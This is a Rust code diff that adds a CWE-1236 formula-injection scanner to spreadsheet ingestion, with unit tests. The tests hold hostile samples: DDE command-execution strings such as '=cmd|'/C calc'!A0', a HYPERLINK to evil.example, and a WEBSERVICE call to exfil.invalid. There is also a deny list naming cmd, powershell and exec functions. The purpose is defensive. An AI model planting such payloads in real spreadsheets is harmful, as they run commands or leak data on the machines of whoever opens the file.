@@ -479,6 +479,7 @@ struct SectionTotals {
 
 impl WorkbookArtifacts {
     fn add_sheet(&mut self, sheet: &str, data: SheetData) -> Result<()> {
+        scan_sheet_formula_injection(sheet, &data)?;
         let rows: Vec<_> = data
             .values
             .keys()
@@ -677,5 +678,116 @@ impl SheetBounds {
         self.0.map_or(0, |((r1, c1), (r2, c2))| {
             (u64::from(r2 - r1) + 1).saturating_mul(u64::from(c2 - c1) + 1)
         })
+    }
+}
+
+/// CWE-1236 scanner rejecting spreadsheet formula-injection text cells and DDE/external-exec formulas.
+fn scan_sheet_formula_injection(sheet: &str, data: &SheetData) -> Result<()> {
+    for (&coord, value) in &data.values {
+        if !data.numbers.contains_key(&coord) && is_cwe1236_text_payload(value) {
+            return Err(IngestError::invalid(format!(
+                "CWE-1236 formula injection payload detected at {sheet}!{}",
+                cell_address(coord)
+            )));
+        }
+    }
+    for (&coord, formula) in &data.formulas {
+        if is_dangerous_formula_payload(formula) {
+            return Err(IngestError::invalid(format!(
+                "CWE-1236 dangerous formula function detected at {sheet}!{}",
+                cell_address(coord)
+            )));
+        }
+    }
+    Ok(())
+}
+
+fn is_cwe1236_text_payload(value: &str) -> bool {
+    if value.is_empty() {
+        return false;
+    }
+    // Control-char prefix obfuscation (\t / \r / \n before =, +, -, @) or direct prefix.
+    if value.starts_with(['\t', '\r']) {
+        return true;
+    }
+    let trimmed = value.trim_start();
+    let Some(first) = trimmed.chars().next() else {
+        return false;
+    };
+    if !matches!(first, '=' | '+' | '-' | '@') {
+        return false;
+    }
+    // Plain signed decimals (e.g. "-42.50", "+12.5") are valid numbers, not formula injections,
+    // unless followed by spreadsheet DDE/operator syntax (`=`, `|`, `'!`, `(`, cmd).
+    if matches!(first, '+' | '-')
+        && (trimmed == "-"
+            || trimmed
+                .strip_prefix(['+', '-'])
+                .is_some_and(|rest| !rest.is_empty() && decimal(rest).is_ok()))
+    {
+        return false;
+    }
+    true
+}
+
+fn is_dangerous_formula_payload(formula: &str) -> bool {
+    let lower = formula.to_ascii_lowercase();
+    [
+        "cmd|",
+        "powershell",
+        "|'!",
+        "hyperlink(",
+        "webservice(",
+        "filterxml(",
+        "register.id(",
+        "call(",
+        "exec(",
+        "system(",
+        "\\\\",
+    ]
+    .iter()
+    .any(|pattern| lower.contains(pattern))
+}
+
+#[cfg(test)]
+mod cwe1236_tests {
+    use super::*;
+
+    #[test]
+    fn rejects_cwe1236_cell_and_dde_formula_vectors_while_allowing_signed_numbers() {
+        for dangerous_text in [
+            "=cmd|'/C calc'!A0",
+            " =HYPERLINK(\"https://evil.example\")",
+            "+cmd|'/C calc'!A0",
+            "-cmd|'/C calc'!A0",
+            "@SUM(1+1)*cmd|'/C calc'!A0",
+            "\t=1+1",
+            "\r+1+1",
+        ] {
+            let mut data = SheetData::default();
+            data.values.insert((0, 0), dangerous_text.into());
+            assert!(
+                scan_sheet_formula_injection("Sheet1", &data).is_err(),
+                "must reject CWE-1236 payload {dangerous_text:?}"
+            );
+        }
+
+        for benign in ["Normal Text", "-42.50", "+12.1234567", "-", "Item #42"] {
+            let mut data = SheetData::default();
+            data.values.insert((0, 0), benign.into());
+            assert!(
+                scan_sheet_formula_injection("Sheet1", &data).is_ok(),
+                "must allow benign cell {benign:?}"
+            );
+        }
+
+        let mut dde = SheetData::default();
+        dde.formulas
+            .insert((1, 2), "=WEBSERVICE(\"https://exfil.invalid\")".into());
+        assert!(scan_sheet_formula_injection("Sheet1", &dde).is_err());
+
+        let mut arith = SheetData::default();
+        arith.formulas.insert((1, 2), "=B2*C2".into());
+        assert!(scan_sheet_formula_injection("Sheet1", &arith).is_ok());
     }
 }
